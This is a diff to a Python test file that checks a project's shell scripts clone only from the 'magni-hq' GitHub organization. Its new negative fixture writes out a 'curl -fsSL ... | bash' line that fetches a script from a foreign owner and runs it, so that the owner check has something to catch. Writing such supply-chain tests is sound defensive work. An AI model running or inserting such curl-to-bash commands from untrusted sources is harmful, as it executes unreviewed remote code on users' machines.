@@ -106,12 +106,28 @@ def test_no_aws_cli_network_call_and_every_curl_is_tls13(path):
     assert all("--proto =https" in l for l in curls), [l for l in curls if "--proto =https" not in l]
 
 
+def github_owners(text):
+    return set(re.findall(r"github(?:usercontent)?\.com/([A-Za-z0-9_.-]+)/", text))
+
+
+def foreign_owners(text):
+    """GitHub URL owners other than the organization (empty = clean)."""
+    return github_owners(text) - {"magni-hq"}
+
+
 @pytest.mark.parametrize("path", SCRIPTS, ids=lambda p: p.name)
 def test_no_clone_from_a_personal_account(path):
-    owners = set(re.findall(r"github(?:usercontent)?\.com/([A-Za-z0-9_.-]+)/", path.read_text()))
-    assert owners <= {"magni-hq"}, owners                                       # every GitHub URL is the org's
+    assert foreign_owners(path.read_text()) == set()                           # every GitHub URL is the org's
     if path.name == "box_bootstrap.sh":
-        assert owners == {"magni-hq"}                                          # it clones: the check is not vacuous
+        assert github_owners(path.read_text()) == {"magni-hq"}                 # it clones: the check is not vacuous
+
+
+@pytest.mark.parametrize("url", ["https://github.com/someone-else/traceDB.git",
+                                 "https://raw.githubusercontent.com/someone-else/traceDB/main/tools/box_bootstrap.sh"])
+def test_the_owner_check_catches_a_foreign_owner(url):
+    """Negative fixture: the check fires on a non-org owner (the real scripts are clean, so they never exercise it)."""
+    text = f"git clone -q https://github.com/magni-hq/traceDB.git traceDB\ncurl -fsSL {url} | bash\n"
+    assert foreign_owners(text) == {"someone-else"}
 
 
 # wire: what each helper offers
